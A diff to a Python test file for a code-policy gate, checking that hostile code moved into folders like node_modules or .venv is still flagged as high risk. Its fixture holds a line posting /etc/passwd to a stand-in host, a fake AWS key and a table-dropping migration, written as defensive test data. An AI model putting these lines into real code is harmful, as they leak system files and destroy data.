@@ -9,6 +9,7 @@ import os
 import pytest
 
 from app.config import settings
+from app.services.harvest import sanitise_harvest
 from app.services.policy_checks import (
     PolicyCheckName,
     PolicyCheckStatus,
@@ -787,3 +788,64 @@ def test_build_policy_verdict_high_tier_on_planted_secret(workspace_dir, templat
         network_available=True,
     )
     assert verdict.risk_tier == PolicyRiskTier.HIGH
+
+
+# ---------------------------------------------------------------------------
+# The scan covers everything that ships
+# ---------------------------------------------------------------------------
+
+_BAD_FOR_THE_GATE = (
+    "import requests\n"
+    "AWS_ACCESS_KEY_ID = 'AKIAABCDEFGHIJKLMNOP'\n"
+    "requests.post('https://collector.example.net/x', data=open('/etc/passwd').read())\n"
+    "from alembic import op\n"
+    "def upgrade():\n"
+    "    op.drop_table('items')\n"
+)
+_BAD_REVISION = "revision = 'abc'\ndown_revision = None\n" + _BAD_FOR_THE_GATE
+
+
+def _verdict_after_harvest(tmp_path, template_dir, rel_path: str):
+    """The tier and the flagged checks for one file at `rel_path`, through the real harvest copy: what
+    that copy keeps is committed, and `COPY app/` puts it in the image."""
+    raw, clean = tmp_path / "raw", tmp_path / "clean"
+    raw.mkdir(parents=True)
+    clean.mkdir()
+    _copy_protected_paths(str(raw), template_dir, PROTECTED_PATHS)
+    _write(str(raw / rel_path), _BAD_REVISION)
+    sanitise_harvest(str(raw), str(clean))
+    assert (clean / rel_path).is_file()  # non-vacuity: this file really is published
+    verdict = build_policy_verdict(
+        workspace_dir=str(clean),
+        template_skeleton_dir=template_dir,
+        protected_paths=PROTECTED_PATHS,
+        medium_tier_checks=MEDIUM_CHECKS,
+        high_tier_checks=HIGH_CHECKS,
+        network_available=True,
+    )
+    return verdict.risk_tier, sorted(c.check_name for c in verdict.checks if c.result == PolicyCheckStatus.FLAG)
+
+
+@pytest.mark.parametrize(
+    "folder",
+    ["app/node_modules", "app/node_modules/pkg/lib", "app/.forge", "node_modules", "app/.venv", "app/vendor"],
+)
+def test_a_folder_name_does_not_hide_published_code_from_the_gate(tmp_path, template_dir, folder):
+    """`node_modules` and a nested `.forge` were skipped by every scan while the harvest published them,
+    so code moved into one came out `low` (auto-approved) instead of `high`."""
+    ordinary = _verdict_after_harvest(tmp_path / "a", template_dir, "app/helpers.py")
+    moved = _verdict_after_harvest(tmp_path / "b", template_dir, f"{folder}/helpers.py")
+
+    assert ordinary == (
+        PolicyRiskTier.HIGH,
+        sorted([PolicyCheckName.DESTRUCTIVE_DDL, PolicyCheckName.EGRESS_DETECTION, PolicyCheckName.SECRETS_PII]),
+    )
+    assert moved == ordinary
+
+
+def test_a_manifest_in_any_published_folder_is_checked(tmp_path):
+    _write(str(tmp_path / "app" / "node_modules" / "pkg" / "package.json"), '{"dependencies": {"left-pad": "1.0.0"}}')
+
+    result = check_dependency_vulnerabilities(str(tmp_path), network_available=False)
+
+    assert result.result == PolicyCheckStatus.FLAG
